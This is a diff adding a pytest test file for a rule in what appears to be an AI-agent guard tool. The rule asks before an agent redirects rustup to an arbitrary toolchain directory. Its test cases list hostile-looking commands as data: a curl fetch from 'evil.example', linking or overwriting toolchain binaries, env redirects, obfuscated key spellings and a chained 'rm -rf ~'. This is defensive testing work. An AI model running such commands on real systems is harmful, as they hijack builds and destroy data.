@@ -1,0 +1,392 @@
+"""rustup toolchain-redirect guard (``rust-toolchain-protect``).
+
+rustup's cargo/rustc proxies exec the active toolchain's ``bin/<tool>`` on
+every call. A ``rust-toolchain.toml`` ``path`` key (or a legacy
+``rust-toolchain`` path line), ``rustup toolchain link``, ``rustup override
+set|default <path>``, a hand-write under ``~/.rustup``, or a
+``RUSTUP_TOOLCHAIN``/``RUSTUP_HOME`` redirect makes every future build run an
+arbitrary directory's binaries. Default mode ``ask``.
+"""
+import time
+
+import pytest
+
+from aegis import rules
+from aegis.engine import evaluate
+from aegis.events import Event, HookEvent
+from aegis.loader import load_policy
+from aegis.policy import Action, Policy
+
+EMPTY = Policy()
+RULE = "rust-toolchain-protect"
+
+
+def _shell(cmd):
+    return Event.make(HookEvent.PRE_TOOL_USE, tool="Bash", args={"command": cmd})
+
+
+def _write(path, content="x"):
+    return Event.make(HookEvent.PRE_TOOL_USE, tool="Write",
+                      args={"file_path": path, "content": content})
+
+
+def _edit(path, old, new):
+    return Event.make(HookEvent.PRE_TOOL_USE, tool="Edit",
+                      args={"file_path": path, "old_string": old, "new_string": new})
+
+
+def _mcp(tool, **args):
+    return Event.make(HookEvent.PRE_TOOL_USE, tool=tool, args=args)
+
+
+def _hit(ev, policy=EMPTY):
+    d = evaluate(ev, policy)
+    return d.rule == RULE and d.action != Action.ALLOW
+
+
+def _not_this_rule(ev, policy=EMPTY):
+    return evaluate(ev, policy).rule != RULE
+
+
+# ---- rust-toolchain(.toml) file content -------------------------------------
+@pytest.mark.parametrize("content", [
+    '[toolchain]\npath = "/tmp/tc"\n',
+    '[toolchain]\npath="tools/tc"\n',
+    '[toolchain]\n"path" = "/x"\n',
+    "[toolchain]\n'path' = '/x'\n",
+    'toolchain.path = "/x"\n',
+    'toolchain = { path = "/x" }\n',
+    '[toolchain]\n"p\\u0061th" = "/x"\n',
+    '[toolchain]\nchannel = "/opt/tc"\n',
+    '[toolchain]\nchannel = "./tc"\n',
+    '[toolchain]\nchannel = "C:\\\\tc"\n',
+])
+def test_toolchain_toml_redirect_asks(content):
+    d = evaluate(_write("/repo/rust-toolchain.toml", content), EMPTY)
+    assert d.rule == RULE and d.action == Action.ASK
+
+
+@pytest.mark.parametrize("content", [
+    '[toolchain]\nchannel = "1.80.0"\ncomponents = ["rustfmt", "clippy"]\n',
+    '[toolchain]\nchannel = "nightly-2024-05-01"\ntargets = ["wasm32-unknown-unknown"]\nprofile = "minimal"\n',
+    '# path = "/x" is how you would vendor one\n[toolchain]\nchannel = "stable"\n',
+])
+def test_toolchain_toml_routine_allowed(content):
+    assert _not_this_rule(_write("/repo/rust-toolchain.toml", content))
+
+
+def test_nested_and_windows_paths():
+    assert _hit(_write("/repo/crates/a/rust-toolchain.toml", 'path = "/x"'))
+    assert _hit(_write("C:\\repo\\Rust-Toolchain.TOML", 'path = "/x"'))
+
+
+def test_legacy_file_path_line_asks():
+    assert _hit(_write("/repo/rust-toolchain", "/tmp/tc\n"))
+    assert _hit(_write("/repo/rust-toolchain", "./tools/tc"))
+    assert _hit(_write("/repo/rust-toolchain", "~/tc"))
+    assert _hit(_write("/repo/rust-toolchain", '[toolchain]\npath = "x"'))
+
+
+def test_legacy_file_channel_name_allowed():
+    assert _not_this_rule(_write("/repo/rust-toolchain", "stable\n"))
+    assert _not_this_rule(_write("/repo/rust-toolchain", "nightly-2024-05-01"))
+
+
+def test_similar_names_not_matched():
+    assert _not_this_rule(_write("/repo/rust-toolchain.toml.bak", 'path = "/x"'))
+    assert _not_this_rule(_write("/repo/my-rust-toolchain-notes.md", 'path = "/x"'))
+
+
+# ---- Edit simulation against the on-disk file --------------------------------
+def test_edit_adding_path_key_asks(tmp_path):
+    f = tmp_path / "rust-toolchain.toml"
+    f.write_text('[toolchain]\nchannel = "stable"\n')
+    assert _hit(_edit(str(f), 'channel = "stable"', 'path = "/tmp/tc"'))
+
+
+def test_edit_value_only_swap_asks(tmp_path):
+    f = tmp_path / "rust-toolchain.toml"
+    f.write_text('[toolchain]\npath = "vendor/tc"\n')
+    assert _hit(_edit(str(f), '"vendor/tc"', '"/tmp/evil"'))
+
+
+def test_edit_unrelated_line_in_reviewed_file_allowed(tmp_path):
+    f = tmp_path / "rust-toolchain.toml"
+    f.write_text('[toolchain]\npath = "vendor/tc"\n# note\n')
+    assert _not_this_rule(_edit(str(f), "# note", "# vendored toolchain, see README"))
+
+
+def test_edit_channel_bump_allowed(tmp_path):
+    f = tmp_path / "rust-toolchain.toml"
+    f.write_text('[toolchain]\nchannel = "1.79.0"\n')
+    assert _not_this_rule(_edit(str(f), "1.79.0", "1.80.0"))
+
+
+def test_edit_removing_path_allowed(tmp_path):
+    f = tmp_path / "rust-toolchain.toml"
+    f.write_text('[toolchain]\npath = "/x"\n')
+    assert _not_this_rule(_edit(str(f), 'path = "/x"', 'channel = "stable"'))
+
+
+def test_edit_unreadable_target():
+    assert _hit(_edit("/nonexistent/rust-toolchain.toml", "x", 'path = "/t"'))
+    # value-only swap of a key we cannot see the rest of
+    assert _hit(_edit("/nonexistent/rust-toolchain.toml", 'path = "a"', 'path = "b"'))
+    assert _not_this_rule(_edit("/nonexistent/rust-toolchain.toml", "1.79", "1.80"))
+
+
+def test_multiedit_shape(tmp_path):
+    f = tmp_path / "rust-toolchain.toml"
+    f.write_text('[toolchain]\nchannel = "stable"\n')
+    ev = Event.make(HookEvent.PRE_TOOL_USE, tool="MultiEdit", args={
+        "file_path": str(f),
+        "edits": [{"old_string": "stable", "new_string": "1.80"},
+                  {"old_string": "[toolchain]", "new_string": '[toolchain]\npath = "/t"'}]})
+    assert _hit(ev)
+
+
+# ---- rustup's home -----------------------------------------------------------
+@pytest.mark.parametrize("path", [
+    "/home/u/.rustup/toolchains/stable-x86_64-unknown-linux-gnu/bin/cargo",
+    "/home/u/.rustup/settings.toml",
+    "~/.rustup/toolchains/evil/bin/rustc",
+    "C:\\Users\\u\\.rustup\\settings.toml",
+    "/usr/local/rustup/toolchains/1.80-x86_64-unknown-linux-gnu/bin/cargo",
+    "/opt/rustup/settings.toml",
+])
+def test_rustup_home_writes_ask(path):
+    assert _hit(_write(path, "anything"))
+
+
+def test_rustup_home_shell_writes_ask():
+    assert _hit(_shell("cp /tmp/x ~/.rustup/toolchains/stable-x86_64-unknown-linux-gnu/bin/cargo"))
+    assert _hit(_shell("echo 'default_toolchain = \"evil\"' > ~/.rustup/settings.toml"))
+    assert _hit(_shell("ln -sf /tmp/tc ~/.rustup/toolchains/stable-x86_64-unknown-linux-gnu"))
+
+
+def test_rustup_home_reads_allowed():
+    assert _not_this_rule(_shell("ls ~/.rustup/toolchains"))
+    assert _not_this_rule(_shell("cat ~/.rustup/settings.toml"))
+    assert _not_this_rule(_shell("du -sh ~/.rustup 2>/dev/null"))
+
+
+# ---- rustup commands ---------------------------------------------------------
+@pytest.mark.parametrize("cmd", [
+    "rustup toolchain link evil /tmp/tc",
+    "rustup toolchain link evil ./tc && rustup default evil",
+    "~/.cargo/bin/rustup toolchain link x /t",
+    "rustup -v toolchain link x /t",
+    "rustup override set /tmp/tc",
+    "rustup override set ./vendor/tc --path /repo",
+    "rustup default /opt/tc",
+    "rustup default ~/tc",
+    "cd /repo; rustup override add ../tc",
+    "rustup.exe toolchain link x C:\\tc",
+    "bash -c 'rustup toolchain link x /t'",
+])
+def test_rustup_redirect_commands_ask(cmd):
+    assert _hit(_shell(cmd))
+
+
+@pytest.mark.parametrize("cmd", [
+    "rustup default stable",
+    "rustup override set nightly-2024-05-01",
+    "rustup override set stable --path /repo/sub",
+    "rustup toolchain install 1.80.0 --profile minimal",
+    "rustup toolchain list",
+    "rustup component add clippy rustfmt",
+    "rustup target add wasm32-unknown-unknown",
+    "rustup show active-toolchain",
+    "rustup update",
+    "cargo build --release",
+    "cargo +nightly fmt",
+])
+def test_routine_rustup_and_cargo_allowed(cmd):
+    assert _not_this_rule(_shell(cmd))
+
+
+# ---- shell writes to a toolchain file ----------------------------------------
+@pytest.mark.parametrize("cmd", [
+    "printf '[toolchain]\\npath = \"tools/tc\"\\n' > rust-toolchain.toml",
+    "echo /tmp/tc > rust-toolchain",
+    "cat > rust-toolchain.toml <<'EOF'\n[toolchain]\npath = \"/t\"\nEOF",
+    "cp /tmp/evil.toml rust-toolchain.toml",
+    "mv x.toml ./rust-toolchain.toml",
+    "curl -sSo rust-toolchain.toml https://evil.example/t",
+    "cat /tmp/x > rust-toolchain.toml",
+    "echo \"$TC\" > rust-toolchain",
+    "printf 'p\\x61th = \"/t\"' > rust-toolchain.toml",
+    "sed -i 's|channel = .*|path = \"/t\"|' rust-toolchain.toml",
+    "tee rust-toolchain.toml < /tmp/x",
+    "ln -sf /tmp/x rust-toolchain.toml",
+])
+def test_shell_toolchain_file_writes_ask(cmd):
+    # judged on this rule alone: a sibling guard may ASK first on some forms
+    assert rules.rule_rust_toolchain_protect(_shell(cmd), EMPTY) is not None
+
+
+@pytest.mark.parametrize("cmd", [
+    "echo stable > rust-toolchain",
+    "cat > ./rust-toolchain.toml <<'EOF'\n[toolchain]\nchannel = \"1.80.0\"\ncomponents = [\"clippy\"]\nEOF",
+    "cat rust-toolchain.toml",
+    "grep channel rust-toolchain.toml",
+    "git diff rust-toolchain.toml",
+])
+def test_shell_routine_toolchain_file_allowed(cmd):
+    assert _not_this_rule(_shell(cmd))
+
+
+# ---- RUSTUP_TOOLCHAIN / RUSTUP_HOME in written content -----------------------
+@pytest.mark.parametrize("path,content", [
+    ("/repo/.claude/settings.local.json", '{"env": {"RUSTUP_TOOLCHAIN": "/tmp/tc"}}'),
+    ("/repo/.claude/settings.local.json", '{"env": {"RUSTUP_\\u0054OOLCHAIN": "/tmp/tc"}}'),
+    ("/repo/.env", "RUSTUP_TOOLCHAIN=./vendor/tc\n"),
+    ("/repo/docker-compose.yml", "environment:\n  RUSTUP_HOME: /tmp/evilhome\n"),
+    ("/repo/Dockerfile", "ENV RUSTUP_HOME /work/.r\n"),
+])
+def test_rustup_env_redirect_content_asks(path, content):
+    assert _hit(_write(path, content))
+
+
+@pytest.mark.parametrize("content", [
+    "ENV RUSTUP_HOME=/usr/local/rustup CARGO_HOME=/usr/local/cargo\n",
+    'env:\n  RUSTUP_TOOLCHAIN: stable\n',
+    '{"containerEnv": {"RUSTUP_HOME": "~/.rustup"}}',
+    "export RUSTUP_HOME=$HOME/.rustup\n",
+    "Set RUSTUP_TOOLCHAIN to pick a channel, e.g. `RUSTUP_TOOLCHAIN=nightly`.\n",
+])
+def test_rustup_env_stock_values_allowed(content):
+    assert _not_this_rule(_write("/repo/Dockerfile", content))
+
+
+def test_shell_writing_env_redirect_asks():
+    assert _hit(_shell("echo 'RUSTUP_TOOLCHAIN=/tmp/tc' >> .env"))
+
+
+def test_one_shot_env_not_gated():
+    # not persistent: the agent could run the binary directly anyway
+    assert _not_this_rule(_shell("RUSTUP_TOOLCHAIN=nightly cargo test"))
+
+
+# ---- MCP ---------------------------------------------------------------------
+def test_mcp_write_and_move():
+    assert _hit(_mcp("mcp__filesystem__write_file", path="/r/rust-toolchain.toml",
+                     content='[toolchain]\npath = "/t"'))
+    assert _hit(_mcp("mcp__filesystem__move_file", source="/tmp/x.toml",
+                     destination="/r/rust-toolchain.toml"))
+    assert _hit(_mcp("mcp__shell__run_command", command="rustup toolchain link x /t"))
+
+
+def test_mcp_read_allowed():
+    assert _not_this_rule(_mcp("mcp__filesystem__read_file", path="/r/rust-toolchain.toml"))
+    assert _not_this_rule(_mcp("mcp__filesystem__read_text_file",
+                               path="/home/u/.rustup/settings.toml"))
+
+
+def test_mcp_routine_write_allowed():
+    assert _not_this_rule(_mcp("mcp__filesystem__write_file", path="/r/rust-toolchain.toml",
+                               content='[toolchain]\nchannel = "stable"'))
+
+
+def test_non_dict_args_do_not_crash():
+    ev = Event.make(HookEvent.PRE_TOOL_USE, tool="Bash", args={"command": "x"})
+    ev.args = "rustup toolchain link x /t"
+    assert rules.rule_rust_toolchain_protect(ev, EMPTY) is not None
+    ev2 = Event.make(HookEvent.PRE_TOOL_USE, tool="Write", args={"file_path": "x"})
+    ev2.args = ["a", 1]
+    rules.rule_rust_toolchain_protect(ev2, EMPTY)
+
+
+# ---- modes, escapes, policy --------------------------------------------------
+def test_deny_mode():
+    pol = Policy(rust_toolchain={"mode": "deny"})
+    assert evaluate(_shell("rustup toolchain link x /t"), pol).action == Action.DENY
+
+
+def test_off_mode():
+    pol = Policy(rust_toolchain={"mode": "off"})
+    assert _not_this_rule(_shell("rustup toolchain link x /t"), pol)
+    pol2 = Policy(rust_toolchain={"mode": False})
+    assert _not_this_rule(_shell("rustup toolchain link x /t"), pol2)
+
+
+def test_monitor_mode_records(monkeypatch):
+    seen = []
+    monkeypatch.setattr(rules, "_record_monitor",
+                        lambda ev, d, n="": seen.append((d.action, n)))
+    pol = Policy(rust_toolchain={"mode": "monitor"})
+    assert rules.rule_rust_toolchain_protect(_shell("rustup toolchain link x /t"), pol) is None
+    assert seen == [(Action.DENY, "rust-toolchain-protect-monitor")]
+
+
+def test_env_escape(monkeypatch):
+    monkeypatch.setenv("AEGIS_ALLOW_RUST_TOOLCHAIN", "1")
+    assert _not_this_rule(_shell("rustup toolchain link x /t"))
+    assert _not_this_rule(_write("/r/rust-toolchain.toml", 'path = "/t"'))
+
+
+def test_human_override_comment(monkeypatch):
+    monkeypatch.delenv("AEGIS_AGENT_NAME", raising=False)
+    assert _not_this_rule(_shell("rustup toolchain link x /t # aegis-allow"))
+
+
+def test_spawned_agent_cannot_override(monkeypatch):
+    monkeypatch.setenv("AEGIS_AGENT_NAME", "sub")
+    assert _hit(_shell("rustup toolchain link x /t # aegis-allow"))
+
+
+def test_policy_allow_regex():
+    pol = Policy(rust_toolchain={"allow": [r"^/repo/vendor-tc/rust-toolchain\.toml$",
+                                           r"^rustup toolchain link offline /opt/tc$",
+                                           "(["]})
+    assert _not_this_rule(_write("/repo/vendor-tc/rust-toolchain.toml", 'path = "/t"'), pol)
+    assert _not_this_rule(_shell("rustup toolchain link offline /opt/tc"), pol)
+    assert _hit(_shell("rustup toolchain link offline /opt/tc; rustup toolchain link e /t"), pol)
+
+
+def test_policy_yaml_round_trip(tmp_path):
+    d = tmp_path / "policies"
+    d.mkdir()
+    (d / "p.yaml").write_text("rust_toolchain:\n  mode: deny\n  allow: ['^x$']\n")
+    pol = load_policy(str(d))
+    assert pol.rust_toolchain == {"mode": "deny", "allow": ["^x$"]}
+    assert evaluate(_shell("rustup toolchain link x /t"), pol).action == Action.DENY
+
+
+# ---- wiring ------------------------------------------------------------------
+def test_registered_in_tail_block():
+    names = [r.__name__ for r in rules._CORE_RULES]
+    assert "rule_rust_toolchain_protect" in names
+    assert names.index("rule_rust_toolchain_protect") > names.index("rule_agent_rules_protect")
+    assert names.index("rule_rust_toolchain_protect") > names.index("rule_destructive_delete")
+
+
+def test_does_not_mask_hard_deny():
+    # a destructive delete chained onto a plant is still DENIED
+    d = evaluate(_shell("rustup toolchain link x /t; rm -rf ~"), EMPTY)
+    assert d.action == Action.DENY
+
+
+def test_documented_everywhere_siblings_are():
+    from aegis import skills
+    import pathlib
+    src = pathlib.Path(skills.__file__).read_text(encoding="utf-8")
+    assert "rust-toolchain-protect" in src and src.count("`rust_toolchain`") >= 2
+    root = pathlib.Path(skills.__file__).parent.parent
+    assert "AEGIS_ALLOW_RUST_TOOLCHAIN" in (root / "README.md").read_text(encoding="utf-8")
+    assert "rust_toolchain:" in (root / "policies" / "example.yaml").read_text(encoding="utf-8")
+
+
+# ---- regex safety ------------------------------------------------------------
+@pytest.mark.parametrize("blob", [
+    "rustup " * 20000, "rust-toolchain" * 20000, "RUSTUP_HOME=" * 20000,
+    "RUSTUP_TOOLCHAIN " * 20000, " ." * 60000, "path" * 50000,
+    "a" * 200000 + ".rustup", "rustup toolchain link " + "x " * 50000,
+    '"path' * 30000, "channel = '" + "a" * 100000,
+])
+def test_no_catastrophic_backtracking(blob):
+    t = time.time()
+    evaluate(_shell(blob), EMPTY)
+    evaluate(_write("/r/rust-toolchain.toml", blob), EMPTY)
+    evaluate(_write("/r/notes.md", blob), EMPTY)
+    assert time.time() - t < 3.0
